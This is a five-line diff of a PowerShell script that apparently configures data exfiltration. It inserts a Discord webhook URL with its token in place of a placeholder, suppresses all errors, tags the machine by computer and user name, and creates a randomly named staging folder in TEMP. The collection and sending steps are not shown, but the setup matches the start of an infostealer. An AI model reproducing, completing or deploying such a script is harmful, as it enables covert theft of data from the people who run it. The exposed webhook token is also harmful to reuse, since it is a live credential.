@@ -1,5 +1,5 @@
 $ErrorActionPreference = "SilentlyContinue"
-$w   = "PASTE_WEBHOOK_HERE"
+$w   = "https://discord.com/api/webhooks/1588061644431302778/6HP3gq0DAh6bAZPrpbbIs6KROyfliK7POx6C5XHySNkO3l3TbvRFF387Ua1t24q9Uyv8"
 $id  = "$env:COMPUTERNAME-$env:USERNAME"
 $d   = Join-Path $env:TEMP ("d" + (Get-Random))
 New-Item -ItemType Directory -Path $d -Force | Out-Null
